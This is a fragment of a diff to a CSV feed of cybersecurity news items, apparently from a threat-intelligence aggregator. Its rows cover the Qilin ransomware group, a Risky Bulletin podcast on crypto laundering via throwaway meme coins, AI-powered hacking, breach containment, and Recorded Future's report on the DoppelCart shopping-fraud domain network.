-da3190ddabaa,e8728b7865d7,2026-11-11 08:00 UTC,"Attacks, Breaches & Threat Intel",NCC Group,Google News: NCC Group,Threat Intelligence; Endpoint Security,Article,Who Runs the Ransomware Group Qilin?,https://news.google.com/rss/articles/CBMifEFVX3lxTE4xWGtiSm1lTklJMXNFdXl1ZGFnQjZfdTNPZ2FvU2M0NGprNkdtc01udmhlUDctTThCUkt2QkRCdjF1cWlBTWRXZDRlM0dDb3RqRndOZ21PQzRnblN2eEFqU1h1WHBiVllTVmtRampMNHJzMXdFbC15YnJISW8?oc=5,,
 d7e4213b4a93,d7e4213b4a93,2026-11-11 12:59 UTC,"Attacks, Breaches & Threat Intel",,Risky Business News,Other/General,Podcast,Risky Bulletin: France blames Iran for supermarket freezer hacks,https://risky.biz/RBNEWS632/,"Risky Bulletin Podcast November 11, 2026 Risky Bulletin: France blames Iran for supermarket freezer hacks Presented by Catalin Cimpanu News Editor Claire Aird Newsreader France...","Risky Bulletin Podcast
 
 November 11, 2026
@@ -37079,8 +36921,8 @@ The group is now trying to launder the stolen funds by creating meme coins to di
 “The launderers' tokens are made to be used once and thrown away. Nobody outside the laundering operation buys them, and their price is whatever the launderers choose to set. That makes them useful as a container, allowing stolen funds to go in on one side of a liquidity pool and come out on the other.”
 
 Image credit: miss.cabul / Shutterstock.com"
-95cb0a354414,95cb0a354414,2026-11-10 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,N/A,Article,"AI-powered hacking demands response within minutes, cybersecurity experts warn",https://news.google.com/rss/articles/CBMiY0FVX3lxTE5OcmE5ZFZpZUNzRUJoZ1RYcGZ5LTVSU1UwZklBMDN3SHB6a3Iyb2ItVzNpTDlfd2s0dFQtanJHa3JoN0lxYWlZTm03R2JRaThhem03MW81TnhRUHEtb2tJaW9ycw?oc=5,,
 5f5143273710,f4f3c6b93ae5,2026-11-10 08:00 UTC,"Attacks, Breaches & Threat Intel",WWT,Google News: WWT,N/A,Article,Illumio Puts Breach Containment at the Center of AI Resilience with WWT’s ARMOR,https://news.google.com/rss/articles/CBMiggFBVV95cUxQeEdWRW9kak94S2JhYUpBTDlsY1lIY29wcmthMTE0WlZmVFF3dWIweU1JM2RhODNYbFRjV2xHa3NYMDJQb1dhM1I4dTdzdWRkWXZMdWFkRXNfWDFWZ2Itb09fano0OWk0M3F4bTJuN1VEN0xnVXNTS1FqbHhQZURzS2tB?oc=5,,
+95cb0a354414,95cb0a354414,2026-11-10 08:00 UTC,"Attacks, Breaches & Threat Intel",Trellix,Google News: Trellix,N/A,Article,"AI-powered hacking demands response within minutes, cybersecurity experts warn",https://news.google.com/rss/articles/CBMiY0FVX3lxTE5OcmE5ZFZpZUNzRUJoZ1RYcGZ5LTVSU1UwZklBMDN3SHB6a3Iyb2ItVzNpTDlfd2s0dFQtanJHa3JoN0lxYWlZTm03R2JRaThhem03MW81TnhRUHEtb2tJaW9ycw?oc=5,,
 d7dcf5614d18,d7dcf5614d18,2026-11-10 00:00 UTC,"Attacks, Breaches & Threat Intel",Recorded Future,Recorded Future,Network Security,Article,"DoppelCart Fraud Network Grows to More Than 250,000 Domains",https://www.recordedfuture.com/blog/doppelcart-fraud-network-grows-domains,"According to subsequent reporting by Malwarebytes and BleepingComputer, fraudulent checkout pages transmit shoppers’ personal and payment information to attacker-controlled...","Summary
 
 This article examines DoppelCart, a large-scale shopping fraud network encompassing approximately 261,700 suspected domains identified by Recorded Future. These fraudulent storefronts copy legitimate retailers’ branding and product listings to deceive shoppers into disclosing personal and payment information, with some also capturing bank-issued verification codes to authorize fraudulent transactions. This research highlights the network’s widespread impersonation of US brands, evolving hosting infrastructure, and use of shared payment-routing configurations and the Medusa e-commerce platform. With approximately 40% of observed DoppelCart websites remaining active, understanding these patterns can help retailers identify brand impersonation and help consumers recognize fraudulent shopping sites.
